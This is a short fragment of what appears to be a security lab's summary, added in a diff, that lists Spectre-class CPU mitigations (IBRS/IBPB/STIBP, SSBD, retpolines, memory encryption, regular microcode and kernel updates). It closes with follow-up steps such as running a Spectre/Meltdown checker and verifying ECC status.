+- **IBRS/IBPB/STIBP** — Spectre v2 mitigations (microcode + kernel)
+- **SSBD** — Spectre v4 (Speculative Store Bypass Disable)
+- **Retpolines** — compiler-level Spectre v2 mitigation
+- **Memory encryption** — AMD SME/SEV, Intel TME/MKTME
+- **Update microcode + kernel regularly** — new side-channels are discovered frequently
+- **After this lab**: run the Spectre/Meltdown checker, verify your ECC status, and run the cache timing demo
